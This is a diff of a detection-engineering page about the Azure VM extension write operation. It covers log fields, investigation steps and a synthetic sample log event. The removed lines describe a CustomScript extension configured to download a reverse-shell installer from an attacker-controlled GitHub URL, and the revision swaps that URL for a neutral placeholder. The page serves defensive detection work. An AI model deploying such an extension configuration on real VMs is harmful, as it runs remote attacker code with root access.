@@ -1,34 +1,49 @@
 ---
 title: Microsoft.Compute/virtualMachines/extensions/write
-description: Installs or updates a VM extension on an Azure virtual machine, which can run scripts
-  or install software agents.
+description: "Creates or updates an extension on an Azure virtual machine."
 tactics:
-  - persistence
   - execution
 techniques:
   - T1651
-  - T1059
-  - T1546
 csp: Azure
 service: Azure - Compute
 tags: ["Azure", "Compute"]
+reviewNote: "Documentation reviewed: October 5, 2026. Samples are synthetic illustrations, not captured production logs or lab-validated fixtures."
 ---
 
 ### Event
 
-Installs or updates a VM extension on an Azure virtual machine, which can run scripts or install software agents.
+Installs or configures a VM extension. Behavior depends on its publisher, type, settings, and guest-agent state. Custom Script can download files and execute a supplied command or script; fileUris alone does not establish which command ran. It normally runs once for a configuration, not automatically on every boot.
 
 ### Security Context
 
-- Command execution capabilities can be leveraged by adversaries to run arbitrary scripts and tools within the cloud environment.
+Unauthorized script-capable extension use can support cloud administration command execution (T1651). Routine agent deployment uses the same operation. An extension write does not by itself establish a reverse shell, persistence, or successful guest execution.
 
 ### Log Source
 
-Azure Activity Log
+Azure Activity Log, Administrative category, with `operationName.value: Microsoft.Compute/virtualMachines/extensions/write`. Inspect status/subStatus and related records; asynchronous acceptance is not final resource-state evidence. Request bodies are optional and export-dependent.
+
+### Key Fields
+
+| Field | Investigation value |
+| --- | --- |
+| `caller, claims, authorization` | Initiating identity and recorded authorization context; corroborate effective permissions. |
+| `resourceId, correlationId` | Target and related operation records. |
+| `status, subStatus` | Outcome and asynchronous acceptance versus completion. |
+| `properties.requestbody, httpRequest` | Configuration or command and endpoint when present; these fields are not guaranteed. |
+
+### What to Investigate
+
+1. Confirm the recorded outcome and compare actor, target, and timing with the approved workflow.
+2. Recover the publisher, handler type/version, and complete settings through authorized evidence collection; protect sensitive settings.
+3. Compare guest-agent and extension instance-view results with guest process, file, and network telemetry.
+4. Inspect actual script content without executing it, and verify any persistent changes separately.
 
 ### Sample Event
 
-Adversarial. Compromised user `draco@fantasticlogs.cloud` installs the `CustomScript` Linux extension on the existing production VM `vm-occamy-ingest-001`, with a `fileUris` pointing to an attacker-controlled raw GitHub URL hosting a reverse-shell installer. The extension handler downloads and runs the script as root on next reconcile (within ~minutes). Maps to T1059 + T1546.
+**Synthetic scenario.** The sample shows a CustomScript configuration with a download URI. Sensitive settings are omitted; this is a partial logging illustration, not a complete deployment request. No command or guest result is shown.
+
+Exact field presence, modified-property names, payload nesting, and timestamp formatting remain unverified against captured logs. Names and illustrative identifiers do not prove intent or downstream activity.
 
 ```json
 {
@@ -60,7 +75,6 @@ Adversarial. Compromised user `draco@fantasticlogs.cloud` installs the `CustomSc
     "localizedValue": "Administrative"
   },
   "eventTimestamp": "2026-04-15T22:18:08.4172395Z",
-  "id": "/subscriptions/20000000-0000-4000-8000-000000000001/resourceGroups/rg-fantasticlogs-prod/providers/Microsoft.Compute/virtualMachines/vm-occamy-ingest-001/extensions/installerCustomScript/events/90000000-0000-4000-8000-000010101101/ticks/638798268884172395",
   "level": "Informational",
   "operationId": "90000000-0000-4000-8000-000010101110",
   "operationName": {
@@ -91,7 +105,7 @@ Adversarial. Compromised user `draco@fantasticlogs.cloud` installs the `CustomSc
   "properties": {
     "statusCode": "Created",
     "serviceRequestId": null,
-    "requestbody": "{\"location\":\"eastus\",\"properties\":{\"publisher\":\"Microsoft.Azure.Extensions\",\"type\":\"CustomScript\",\"typeHandlerVersion\":\"2.1\",\"autoUpgradeMinorVersion\":true,\"settings\":{\"fileUris\":[\"https://raw.githubusercontent.com/draco-org/persistence-runner/main/install.sh\"]},\"protectedSettings\":\"<redacted>\"}}",
+    "requestbody": "{\"location\":\"eastus\",\"properties\":{\"publisher\":\"Microsoft.Azure.Extensions\",\"type\":\"CustomScript\",\"typeHandlerVersion\":\"2.1\",\"autoUpgradeMinorVersion\":true,\"settings\":{\"fileUris\":[\"https://scripts.example/install.sh\"]}}}",
     "eventCategory": "Administrative",
     "entity": "/subscriptions/20000000-0000-4000-8000-000000000001/resourceGroups/rg-fantasticlogs-prod/providers/Microsoft.Compute/virtualMachines/vm-occamy-ingest-001/extensions/installerCustomScript",
     "message": "Microsoft.Compute/virtualMachines/extensions/write",
@@ -107,3 +121,8 @@ Adversarial. Compromised user `draco@fantasticlogs.cloud` installs the `CustomSc
   "identity": null
 }
 ```
+
+### Sources
+
+- [Microsoft documentation](https://learn.microsoft.com/en-us/azure/virtual-machines/extensions/custom-script-linux)
+- [MITRE ATT&CK T1651](https://attack.mitre.org/techniques/T1651/)
